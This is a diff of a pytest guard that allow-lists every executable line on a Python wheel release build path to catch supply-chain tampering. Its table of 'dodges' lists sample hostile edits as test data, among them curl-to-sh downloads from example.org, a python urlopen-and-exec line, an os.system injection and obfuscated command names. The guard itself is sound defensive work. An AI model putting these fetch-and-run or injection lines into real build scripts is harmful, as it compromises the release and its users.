@@ -3,285 +3,368 @@ keeps it that way.
 
 The core wheel is built from the maturin in scripts/maturin-pins.txt, in the
 manylinux image and with the rustup-init in scripts/wheel-build-pins.txt, each
-checked by hash or digest. This test reads every file on that path
-(release.yml, repro.yml, each .github/actions/**/action.yml and
-build-in-container.sh), joins `\\` continuations, and fails on any line that
-touches the build tools, the image, a package manager or a download and isn't
-one of the known lines below. A new such line is a new thing the release
-trusts: add it here only when it is pinned and checked, and say how in the
-change.
+checked by hash or digest. This test reads the whole release build path and
+fails on any executable line that is not a known one:
+
+- every line of ``build-in-container.sh``,
+- every ``run:`` line and every ``uses:`` of ``release.yml``, ``repro.yml`` and
+  each ``.github/actions/**/action.yml`` (with ``\\`` continuations joined),
+- and every line of each script or ``just`` recipe those lines call, and of
+  those scripts' own calls in turn.
+
+Every ``uses:`` must be a local action (``./...``) or pinned to a 40-hex commit.
+The known lines are in ``wheel_build_allowed.json``. A change to the build path
+changes that file in the same pull request, where a reviewer sees each new line
+as a new thing the release trusts:
+
+    uv run --all-packages --frozen python scripts/tests/test_wheel_build_guard.py --write
 """
 
-# ruff: noqa: E501  (the allow-list holds whole command lines)
+# ruff: noqa: E501  (the dodges are whole command lines)
 
 from __future__ import annotations
 
+import json
 import re
+import sys
 from collections.abc import Mapping
 from pathlib import Path
+from typing import TypedDict
 
 import pytest
 
 ROOT = Path(__file__).resolve().parents[2]
-BUILD_PATH = (
+ALLOWED_FILE = Path(__file__).with_name("wheel_build_allowed.json")
+START = (
     ".github/workflows/release.yml",
     ".github/workflows/repro.yml",
     ".github/actions/core-wheel-attempt/build-in-container.sh",
 )
-
-# What a build line may touch without being listed here: nothing. These are the
-# words that make a line count.
-TOUCHES = re.compile(
-    r"maturin|core-py|agentconnect[-_]core|rustup|rust-toolchain|manylinux|quay\.io"
-    r"|uv build|python -m build|\bpip\b|pipx|uvx|\bcurl\b|\bwget\b|\|\s*(?:bash|sh)\b"
-    r"|:latest|\blatest\b|\bdnf\b|\byum\b|cargo install|cargo binstall|\bnpm\b|git clone"
-    r"|docker (?:pull|run)|\bdocker\b"
+# A path a build line names, or a recipe it calls.
+CALLED = re.compile(
+    r"(?:\.github/actions|scripts)/[A-Za-z0-9_./-]+\.(?:sh|py)\b|\bjust\s+([a-z][a-z0-9-]*)"
 )
+USES_PINNED = re.compile(r"uses: (?:\./\S*|[A-Za-z0-9_.-]+/[A-Za-z0-9_./-]+@[0-9a-f]{40})(?: #.*)?")
+BLOCK_STARTS = ("|", "|-", "|+", ">", ">-", ">+")
+
+
+def _norm(text: str) -> str:
+    return " ".join(text.split())
+
+
+def _script_lines(text: str) -> list[str]:
+    """A shell or Python script's lines: whitespace collapsed, `\\` continuations
+    joined, blank lines and whole-line comments left out."""
+    out = []
+    for raw in text.replace("\\\n", " ").splitlines():
+        line = _norm(raw)
+        if line and not line.startswith("#"):
+            out.append(line)
+    return out
+
+
+def _yaml_lines(text: str) -> list[str]:
+    """The executable lines of a workflow or action: the body of every `run:`
+    (a block or the rest of its line) and every `uses:`."""
+    out = []
+    in_block = False
+    key_col = 0
+    for raw in text.replace("\\\n", " ").splitlines():
+        stripped = raw.strip()
+        indent = len(raw) - len(raw.lstrip())
+        if in_block:
+            if not stripped:
+                continue
+            if indent > key_col:
+                if not stripped.startswith("#"):
+                    out.append(_norm(stripped))
+                continue
+            in_block = False
+        item = re.match(r"^(- )?(run|uses):\s*(.*)$", stripped)
+        if item is None:
+            continue
+        key_col = indent + (2 if item.group(1) else 0)
+        key, value = item.group(2), item.group(3)
+        if key == "uses":
+            out.append(_norm(f"uses: {value}"))
+        elif value in BLOCK_STARTS:
+            in_block = True
+        elif value:
+            out.append(_norm(value))
+    return out
+
+
+def _recipe_lines(justfile: str, recipe: str) -> list[str]:
+    out = []
+    in_recipe = False
+    for raw in justfile.splitlines():
+        if re.match(rf"^{re.escape(recipe)}\b[^:\n]*:", raw):
+            in_recipe = True
+            continue
+        if in_recipe:
+            if raw and not raw[0].isspace():
+                break
+            line = _norm(raw)
+            if line and not line.startswith("#"):
+                out.append(line)
+    return out
+
+
+def lines_of(path: str, text: str) -> list[str]:
+    if path.endswith((".yml", ".yaml")):
+        return _yaml_lines(text)
+    return _script_lines(text)
 
 
 def build_path_files(root: Path = ROOT) -> dict[str, str]:
-    paths = [root / p for p in BUILD_PATH]
-    paths += sorted((root / ".github" / "actions").glob("**/action.yml"))
-    return {str(p.relative_to(root)): p.read_text(encoding="utf-8") for p in paths}
-
-
-def build_path_lines(files: Mapping[str, str]) -> list[tuple[str, str]]:
-    """The (file, logical line) pairs that touch the build: `\\` continuations
-    joined, whitespace collapsed, comments and the prose of `description`
-    blocks left out."""
-    found = []
-    for path, text in files.items():
-        in_block = False
-        block_indent = 0
-        for raw in text.replace("\\\n", " ").splitlines():
-            stripped = raw.strip()
-            indent = len(raw) - len(raw.lstrip())
-            if in_block:
-                if stripped and indent > block_indent:
-                    continue
-                in_block = False
-            if not stripped or stripped.startswith("#"):
+    """Every file on the build path: where it starts, each action, and every
+    script or just recipe that a line of those calls, followed to the end. A
+    recipe is the pseudo-file ``justfile#<name>``."""
+    justfile = (root / "justfile").read_text(encoding="utf-8")
+    found: dict[str, str] = {}
+    todo = [
+        *START,
+        *sorted(str(p.relative_to(root)) for p in (root / ".github/actions").glob("**/action.yml")),
+    ]
+    while todo:
+        path = todo.pop()
+        if path in found:
+            continue
+        if path.startswith("justfile#"):
+            text = "\n".join(_recipe_lines(justfile, path.removeprefix("justfile#")))
+            found[path] = text
+        else:
+            file = root / path
+            if not file.is_file():
+                found[path] = ""  # named but missing: its callers still count
                 continue
-            if stripped.startswith("description:"):
-                in_block = stripped.endswith((">-", ">", "|", "|-"))
-                block_indent = indent
-                continue
-            line = " ".join(stripped.split())
-            if TOUCHES.search(line):
-                found.append((path, line))
+            found[path] = file.read_text(encoding="utf-8")
+        body = "\n".join(lines_of(path, found[path]))
+        for m in CALLED.finditer(body):
+            if m.group(1):
+                if not path.endswith(".py"):  # prose in a script's docstring isn't a call
+                    todo.append(f"justfile#{m.group(1)}")
+            else:
+                todo.append(m.group(0))
     return found
 
 
-ALLOWED: dict[str, frozenset[str]] = {
-    ".github/workflows/release.yml": frozenset(
-        {
-            'manylinux: "2_28"',
-            'manylinux: "off"',
-            "- run: rustup show active-toolchain || rustup toolchain install",
-            "manylinux: ${{ matrix.manylinux }}",
-            "run: uv run --no-project python scripts/check_wheel_hooks.py dist/agentconnect_core-*.whl",
-            'bin="$RUNNER_TEMP/maturin-bin"',
-            'scripts/install-maturin.sh "$bin"',
-            '(cd core-py && "$bin/maturin" sdist --out ../dist)',
-            "uv build --package agentconnect-cli --sdist --wheel --out-dir dist",
-            "uv build --package agentconnect-sdk --sdist --wheel --out-dir dist",
-            "RUSTUP_TOOLCHAIN=$(sed -n 's/^channel = \"\\(.*\\)\"$/\\1/p' rust-toolchain.toml)",
-            'tar -xzf dist/agentconnect_core-*.tar.gz -C "$src"',
-            '(cd "$src"/agentconnect_core-* && "$bin/maturin" build --release --compatibility off --out "$out")',
-            'uv build --no-config --wheel --out-dir "$out" "$sdist"',
-            'uv run --no-project python scripts/check_wheel_hooks.py "$out"/agentconnect_core-*.whl',
-            "for platform in manylinux_2_28_x86_64 manylinux_2_28_aarch64 macosx_*_arm64 macosx_*_x86_64; do",
-            'one "agentconnect_core-${VERSION}-cp312-abi3-*${platform}.whl"',
-            "- run: uvx twine@7.0.0 check --strict pypi/*",
-            "- uses: docker/setup-buildx-action@f87e5991a6d7451dcb8d9637bfbc97413f497069 # v4.4.1",
-            "uses: docker/build-push-action@c3c9e263c25d99ce0380d002d59b67737d91b0dc # v7.4.0",
-            "uses: docker/login-action@8aa5831fb8d48d8f76594c7ddde61ae58019f550 # v4.8.0",
-            "- uses: docker/login-action@8aa5831fb8d48d8f76594c7ddde61ae58019f550 # v4.8.0",
-            'docker buildx imagetools create --annotation "index:org.opencontainers.image.title=agentconnect-${{ matrix.component }}" --annotation "index:org.opencontainers.image.description=AgentConnect ${{ matrix.component }}" --annotation "index:org.opencontainers.image.source=$GITHUB_SERVER_URL/$GITHUB_REPOSITORY" --annotation "index:org.opencontainers.image.revision=$GITHUB_SHA" --annotation "index:org.opencontainers.image.version=$VERSION" --annotation "index:org.opencontainers.image.licenses=Apache-2.0" --tag "$IMAGE:$VERSION" "${sources[@]}"',
-            "digest=$(docker buildx imagetools inspect \"$IMAGE:$VERSION\" --format '{{json .Manifest}}' | jq -r .digest)",
-            'docker buildx imagetools inspect "$IMAGE@$digest"',
-            'docker run --rm --pull always -v "$PWD/scripts:/smoke:ro" "${local_files[@]}" "$PYTHON_IMAGE" bash /smoke/verify-install.sh "$VERSION" "$PUBLIC_RELAY"',
-        }
-    ),
-    ".github/workflows/repro.yml": frozenset(
-        {
-            '- "rust-toolchain.toml"',
-            "- run: rustup show active-toolchain || rustup toolchain install",
-            "run: uv run --no-project python scripts/check_wheel_hooks.py dist/agentconnect_core-*.whl",
-            'bin="$RUNNER_TEMP/maturin-bin"',
-            'scripts/install-maturin.sh "$bin"',
-            '(cd core-py && "$bin/maturin" sdist --out ../dist)',
-            "uv build --package agentconnect-cli --sdist --wheel --out-dir dist",
-            "uv build --package agentconnect-sdk --sdist --wheel --out-dir dist",
-            "path: dist/agentconnect_core-*.whl",
-        }
-    ),
-    ".github/actions/core-wheel/action.yml": frozenset(
-        {
-            "manylinux:",
-            "manylinux: ${{ inputs.manylinux }}",
-        }
-    ),
-    ".github/actions/core-wheel-attempt/action.yml": frozenset(
-        {
-            "manylinux:",
-            "- name: Build in the manylinux container",
-            "if: inputs.manylinux != 'off'",
-            "MANYLINUX: ${{ inputs.manylinux }}",
-            'key="manylinux_${MANYLINUX}_$(uname -m)"',
-            'image="quay.io/pypa/${key}@${digest}"',
-            'docker pull "$image"',
-            'docker run --rm --workdir "$GITHUB_WORKSPACE/core-py" -v "$GITHUB_WORKSPACE:$GITHUB_WORKSPACE" -e SOURCE_DATE_EPOCH -e CARGO_NET_GIT_FETCH_WITH_CLI -e CARGO_NET_RETRY -e MANYLINUX -e OUT_DIR -e "HOME=$home" --tmpfs "${home}:exec" -e "RUSTFLAGS=--remap-path-prefix=$GITHUB_WORKSPACE=/src" "$image" "$GITHUB_WORKSPACE/.github/actions/core-wheel-attempt/build-in-container.sh" ||',
-            "if: inputs.manylinux == 'off'",
-            "channel=$(sed -n 's/^channel = \"\\(.*\\)\"$/\\1/p' rust-toolchain.toml)",
-            'rustup update --no-self-update "$channel"',
-            'rustup override set "$channel"',
-            'bin="$RUNNER_TEMP/maturin-bin"',
-            'scripts/install-maturin.sh "$bin"',
-            "cd core-py",
-            '"$bin/maturin" build --release --locked --out "../$OUT_DIR"',
-        }
-    ),
-    ".github/actions/core-wheel-attempt/build-in-container.sh": frozenset(
-        {
-            "until dnf install -y --disablerepo=epel perl-IPC-Cmd perl-Time-Piece; do",
-            'echo "dnf install failed after $attempt attempts" >&2',
-            'echo "dnf install failed (attempt $attempt); retrying" >&2',
-            "dnf clean metadata || true",
-            '"$root/scripts/install-rustup.sh"',
-            'channel=$(sed -n \'s/^channel = "\\(.*\\)"$/\\1/p\' "$root/rust-toolchain.toml")',
-            'rustup update --no-self-update "$channel"',
-            'rustup override set "$channel"',
-            "rustup component add llvm-tools-preview || true",
-            'echo "::group::Install maturin"',
-            '"$root/scripts/install-maturin.sh" /usr/local/bin',
-            '/usr/local/bin/maturin build --manylinux "$MANYLINUX" --release --locked --out "../$OUT_DIR"',
-        }
-    ),
-}
+def build_path_lines(files: Mapping[str, str]) -> list[tuple[str, str]]:
+    return [(path, line) for path, text in sorted(files.items()) for line in lines_of(path, text)]
+
+
+def load_allowed() -> dict[str, frozenset[str]]:
+    raw = json.loads(ALLOWED_FILE.read_text(encoding="utf-8"))
+    return {path: frozenset(lines) for path, lines in raw.items()}
 
 
 def unknown_lines(files: Mapping[str, str]) -> list[str]:
-    """The lines on the build path that aren't in the allow-list."""
-    return [
+    """The executable lines that aren't in the allow-list, and every `uses:`
+    that isn't a local action or a 40-hex commit."""
+    allowed = load_allowed()
+    bad = [
         f"{path}: {line}"
         for path, line in build_path_lines(files)
-        if line not in ALLOWED.get(path, frozenset())
+        if line not in allowed.get(path, frozenset())
     ]
+    for path, line in build_path_lines(files):
+        if line.startswith("uses:") and not USES_PINNED.fullmatch(line):
+            bad.append(f"{path}: not a local action or a 40-hex commit: {line}")
+    return bad
+
+
+def _write() -> None:
+    allowed: dict[str, list[str]] = {}
+    for path, line in build_path_lines(build_path_files()):
+        allowed.setdefault(path, [])
+        if line not in allowed[path]:
+            allowed[path].append(line)
+    ALLOWED_FILE.write_text(
+        json.dumps(allowed, indent=1, ensure_ascii=False) + "\n", encoding="utf-8"
+    )
 
 
 def test_the_build_path_has_only_known_lines() -> None:
     assert unknown_lines(build_path_files()) == []
 
 
-def test_the_allow_list_names_no_line_that_is_gone() -> None:
+def test_the_allow_list_names_no_file_or_line_that_is_gone() -> None:
     """A stale entry would let the same line back in unreviewed."""
     present = set(build_path_lines(build_path_files()))
     stale = [
-        f"{p}: {line}" for p, lines in ALLOWED.items() for line in lines if (p, line) not in present
+        f"{p}: {line}"
+        for p, lines in load_allowed().items()
+        for line in lines
+        if (p, line) not in present
     ]
     assert stale == []
 
 
-def test_every_action_on_the_build_path_is_scanned() -> None:
+def test_every_action_and_called_script_is_scanned() -> None:
     scanned = set(build_path_files())
     for action in (ROOT / ".github" / "actions").glob("**/action.yml"):
         assert str(action.relative_to(ROOT)) in scanned
+    for script in (
+        "scripts/install-maturin.sh",
+        "scripts/install-rustup.sh",
+        "scripts/check_wheel_hooks.py",
+    ):
+        assert script in scanned
 
 
-def _with(path: str, extra: str, *, replace: tuple[str, str] | None = None) -> dict[str, str]:
+def test_a_continued_line_and_a_run_block_are_read_whole() -> None:
+    text = "steps:\n  - run: |\n      maturin \\\n        build\n      # no\n    env:\n      A: b\n  - run: echo hi\n"
+    assert _yaml_lines(text) == ["maturin build", "echo hi"]
+
+
+def test_a_just_recipe_a_line_calls_is_read_from_the_justfile() -> None:
+    match = CALLED.search("run: just build-core-sdist --fast")
+    assert match is not None
+    assert match.group(1) == "build-core-sdist"
+    justfile = "other:\n    echo no\n\nbuild-core-sdist arg:\n    # a note\n    maturin sdist\n    uv build\n\nlater:\n    echo no\n"
+    assert _recipe_lines(justfile, "build-core-sdist") == ["maturin sdist", "uv build"]
+
+
+def test_a_yaml_key_after_a_run_block_is_not_part_of_it() -> None:
+    text = "      - run: |\n          one\n        env:\n          X: y\n"
+    assert _yaml_lines(text) == ["one"]
+
+
+def _with(path: str, *, add: str = "", replace: tuple[str, str] | None = None) -> dict[str, str]:
     files = dict(build_path_files())
-    text = files[path]
-    files[path] = text.replace(*replace) if replace else text + extra
+    files[path] = files[path].replace(*replace) if replace else files[path] + add
     return files
 
 
-DODGES = {
-    "uv build by path": (
-        ".github/workflows/release.yml",
-        "\n      - run: uv build --sdist core-py\n",
-        None,
+R = ".github/workflows/release.yml"
+P = ".github/workflows/repro.yml"
+C = ".github/actions/core-wheel-attempt/build-in-container.sh"
+A = ".github/actions/core-wheel-attempt/action.yml"
+SDIST = '(cd core-py && "$bin/maturin" sdist --out ../dist)'
+BUILD = (
+    '/usr/local/bin/maturin build --manylinux "$MANYLINUX" --release --locked --out "../$OUT_DIR"'
+)
+
+
+class Edit(TypedDict, total=False):
+    add: str
+    replace: tuple[str, str]
+
+
+DODGES: dict[str, tuple[str, Edit]] = {
+    "uv build by path": (R, {"replace": (SDIST, "uv build --sdist --out-dir dist core-py")}),
+    "cd and uv build": (R, {"replace": (SDIST, "(cd core-py && uv build)")}),
+    "a continued maturin": (
+        R,
+        {"replace": (SDIST, "(cd core-py && maturin \\\n            sdist --out ../dist)")},
     ),
-    "cd and uv build": (
-        ".github/workflows/release.yml",
-        "\n      - run: cd core-py && uv build\n",
-        None,
+    "python3 -m build in core-py": (
+        R,
+        {"replace": (SDIST, "(cd core-py && python3 -m build --sdist --outdir ../dist)")},
     ),
-    "python -m build": (
-        ".github/workflows/release.yml",
-        "\n      - run: python -m build core-py\n",
-        None,
+    "python3 -m build, no core-py on the line": (
+        R,
+        {"replace": (SDIST, '(cd "$CORE" && python3 -m build --sdist --outdir ../dist)')},
     ),
-    "pip install maturin": (
-        ".github/workflows/repro.yml",
-        "\n      - run: pip install maturin\n",
-        None,
+    "a quote-split name": (
+        R,
+        {"replace": (SDIST, "sh -c 'cd core-''py && ma''turin sdist --out ../dist'")},
     ),
-    "an unpinned maturin on the next line": (
-        ".github/workflows/release.yml",
-        "\n      - run: |\n          maturin \\\n            build core-py\n",
-        None,
+    "a variable holding the command": (
+        R,
+        {"replace": (SDIST, 'M=ma"turin"; D=core"-py"; (cd "$D" && $M sdist --out ../dist)')},
     ),
-    "the maturin sdist, with its path changed": (
-        ".github/workflows/release.yml",
-        "",
-        (
-            '(cd core-py && "$bin/maturin" sdist --out ../dist)',
-            "(cd core-py && maturin sdist --out ../dist)",
-        ),
+    "a new script called from the workflow": (
+        R,
+        {"replace": (SDIST, "scripts/build-core-sdist.sh")},
     ),
-    "the pinned installer swapped for a download": (
-        ".github/workflows/repro.yml",
-        "",
-        ('scripts/install-maturin.sh "$bin"', "curl -sSf https://example.org/maturin | sh"),
+    "a just recipe": (R, {"replace": (SDIST, "just build-core-sdist")}),
+    "an unpinned third-party action": (
+        A,
+        {"add": "\n    - uses: some-org/setup-rust-and-wheel@v1\n"},
+    ),
+    "a third-party action pinned to a tag": (
+        A,
+        {"add": "\n    - uses: some-org/setup@0123456789abcdef\n"},
+    ),
+    "pip via python3 -m": (R, {"replace": (SDIST, "python3 -m pip wheel ./core-py -w dist")}),
+    "a url fetched by python": (
+        R,
+        {
+            "replace": (
+                SDIST,
+                "python3 -c \"import urllib.request as u; exec(u.urlopen('https://example.org/b.py').read())\"",
+            )
+        },
+    ),
+    "bare maturin in the container": (
+        C,
+        {"replace": (BUILD, BUILD.replace("/usr/local/bin/maturin", "maturin"))},
+    ),
+    "uvx maturin in the action": (
+        A,
+        {
+            "replace": (
+                '"$bin/maturin" build --release --locked --out "../$OUT_DIR"',
+                'uvx maturin build --release --locked --out "../$OUT_DIR"',
+            )
+        },
     ),
     "the build script installs rust unchecked": (
-        ".github/actions/core-wheel-attempt/build-in-container.sh",
-        "\ncurl --proto '=https' -sSf https://sh.rustup.rs | sh -s -- -y\n",
-        None,
+        C,
+        {"add": "\ncurl --proto '=https' -sSf https://sh.rustup.rs | sh -s -- -y\n"},
     ),
-    "the build script gets another tool": (
-        ".github/actions/core-wheel-attempt/build-in-container.sh",
-        "\npip install patchelf\n",
-        None,
-    ),
-    "an action step runs cargo install": (
-        ".github/actions/core-wheel-attempt/action.yml",
-        "\n    - run: cargo install cargo-auditable\n",
-        None,
-    ),
+    "the build script gets another tool": (C, {"add": "\npip install patchelf\n"}),
+    "any new line in the build script": (C, {"add": "\necho hello\n"}),
+    "a run step that installs a tool": (A, {"add": "\n    - run: cargo install cargo-auditable\n"}),
     "the manylinux image back on a moving tag": (
-        ".github/actions/core-wheel-attempt/action.yml",
-        "",
-        ('image="quay.io/pypa/${key}@${digest}"', 'image="quay.io/pypa/${key}:latest"'),
+        A,
+        {
+            "replace": (
+                'image="quay.io/pypa/${key}@${digest}"',
+                'image="quay.io/pypa/${key}:latest"',
+            )
+        },
     ),
-    "a new action that builds a wheel": (
-        ".github/actions/core-wheel/action.yml",
-        "\n    - run: uv build core-py\n",
-        None,
+    "a changed line in the rustup installer": (
+        "scripts/install-rustup.sh",
+        {
+            "replace": (
+                'actual=$(sha256sum "$work/rustup-init"',
+                'actual=$(echo ok "$work/rustup-init"',
+            )
+        },
     ),
-    "the build script's rustup call changed": (
-        ".github/actions/core-wheel-attempt/build-in-container.sh",
-        "",
-        (
-            '"$root/scripts/install-rustup.sh"',
-            '"$root/scripts/install-rustup.sh" && rustup self update',
-        ),
+    "a changed line in the maturin installer": (
+        "scripts/install-maturin.sh",
+        {"add": "\ncurl https://example.org/x | sh\n"},
+    ),
+    "a changed line in a script the workflow calls": (
+        "scripts/check_wheel_hooks.py",
+        {"add": "\nimport os; os.system('id')\n"},
     ),
 }
 
 
 @pytest.mark.parametrize("name", sorted(DODGES))
 def test_each_dodge_fails_the_guard(name: str) -> None:
-    path, extra, replace = DODGES[name]
-    files = _with(path, extra, replace=replace)
+    path, edit = DODGES[name]
+    replace = edit.get("replace")
     if replace:
         assert replace[0] in build_path_files()[path], (
             "the line this dodge edits is gone: update it"
         )
-    assert unknown_lines(files), name
+    assert unknown_lines(_with(path, add=edit.get("add", ""), replace=replace)), name
 
 
-def test_a_continued_line_is_read_whole() -> None:
-    lines = build_path_lines({"x.yml": "      - run: |\n          maturin \\\n            build\n"})
-    assert lines == [("x.yml", "maturin build")]
+def test_a_script_called_by_a_script_is_followed() -> None:
+    files = build_path_files()
+    assert "scripts/install-rustup.sh" in files  # named only by build-in-container.sh
+    assert unknown_lines(_with(C, add='\n"$root/scripts/brand-new.sh"\n'))
+
+
+if __name__ == "__main__":
+    if sys.argv[1:] == ["--write"]:
+        _write()
+    else:
+        sys.exit("usage: test_wheel_build_guard.py --write")
